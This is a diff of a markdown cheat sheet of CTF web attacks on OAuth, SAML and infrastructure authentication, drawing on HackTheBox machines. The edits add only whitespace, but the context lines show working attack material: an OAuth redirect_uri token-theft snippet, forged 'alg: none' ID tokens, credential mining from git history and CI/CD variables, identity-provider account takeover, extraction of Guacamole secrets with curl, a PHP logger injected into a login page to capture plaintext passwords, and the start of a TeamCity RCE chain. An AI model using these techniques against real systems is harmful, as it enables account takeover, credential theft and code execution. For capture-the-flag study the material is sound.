@@ -1,6 +1,7 @@
 # CTF Web - OAuth, SAML & Infrastructure Auth Attacks
 
 ## Table of Contents
+
 - [OAuth/OIDC Exploitation](#oauthoidc-exploitation)
   - [Open Redirect Token Theft](#open-redirect-token-theft)
   - [OIDC ID Token Manipulation](#oidc-id-token-manipulation)
@@ -21,6 +22,7 @@ For JWT/JWE token attacks, see [auth-jwt.md](auth-jwt.md). For general auth bypa
 ## OAuth/OIDC Exploitation
 
 ### Open Redirect Token Theft
+
 ```python
 # OAuth authorization with redirect_uri manipulation
 # If redirect_uri validation is weak, steal tokens via open redirect
@@ -45,6 +47,7 @@ params = {
 ```
 
 ### OIDC ID Token Manipulation
+
 ```python
 # If server accepts unsigned tokens (alg: none)
 import jwt, json, base64
@@ -63,6 +66,7 @@ forged = f"{new_header.decode()}.{new_payload.decode()}."
 ```
 
 ### OAuth State Parameter CSRF
+
 ```python
 # Missing or predictable state parameter allows CSRF
 # Attacker initiates OAuth flow, captures callback URL with auth code
@@ -117,6 +121,7 @@ fetch('https://target.com/api/user/profile', {
 ## Git History Credential Leakage (Barrier HTB)
 
 Secrets removed in later commits remain in git history. Search the full diff history for deleted credentials:
+
 ```bash
 git log --all --oneline
 git show <first_commit>
@@ -131,6 +136,7 @@ git log -p --all -S "password"
 ## CI/CD Variable Credential Theft (Barrier HTB)
 
 CI/CD (Continuous Integration/Continuous Deployment) variable settings store secrets (API tokens, passwords) readable by project admins. These are often admin-level tokens for connected services (authentik, Vault, AWS).
+
 ```bash
 # GitLab: Settings -> CI/CD -> Variables (visible to project admins)
 # GitHub: Settings -> Secrets and variables -> Actions
@@ -146,6 +152,7 @@ CI/CD (Continuous Integration/Continuous Deployment) variable settings store sec
 Exploits an admin API token for identity providers (authentik, Keycloak, Okta) to take over any user account.
 
 **Attack chain:**
+
 1. Enumerate users: `GET /api/v3/core/users/`
 2. Set target user's password: `POST /api/v3/core/users/{pk}/set_password/`
 3. Check authentication flow stages — if MFA (Multi-Factor Authentication) has `not_configured_action: skip`, it auto-skips when no MFA devices are configured
@@ -160,6 +167,7 @@ Exploits an admin API token for identity providers (authentik, Keycloak, Okta) t
 Automates SAML (Security Assertion Markup Language) SSO login for services like Guacamole or internal apps when you control IdP (Identity Provider) credentials.
 
 **Steps:**
+
 1. Start login flow at the service — capture `SAMLRequest` + `RelayState` from the redirect
 2. Authenticate with IdP (via API or session)
 3. Submit IdP's signed `SAMLResponse` + original `RelayState` to service callback
@@ -172,6 +180,7 @@ Automates SAML (Security Assertion Markup Language) SSO login for services like 
 ## Apache Guacamole Connection Parameter Extraction (Barrier HTB)
 
 Apache Guacamole stores SSH keys, passwords, and connection details in MySQL. Extract them with DB access or an authenticated API token:
+
 ```bash
 # Via API with auth token
 curl "http://TARGET:8080/guacamole/api/session/data/mysql/connections/1/parameters?token=$TOKEN"
@@ -192,6 +201,7 @@ JOIN guacamole_connection_parameter cp ON c.connection_id = cp.connection_id;
 ## Login Page Poisoning for Credential Harvesting (Watcher HTB)
 
 Injects a credential logger into the web app login page to capture plaintext passwords:
+
 ```php
 // Add after successful login check in index.php:
 $f = fopen('/dev/shm/creds.txt', 'a+');
@@ -208,6 +218,7 @@ Wait for automated logins (bots, cron scripts). Check audit logs for frequently-
 ## TeamCity REST API RCE (Watcher HTB)
 
 Exploits TeamCity admin credentials to achieve RCE (Remote Code Execution) through build step injection:
+
 ```bash
 # 1. Create project
 curl -X POST 'http://HOST:8111/httpAuth/app/rest/projects' \
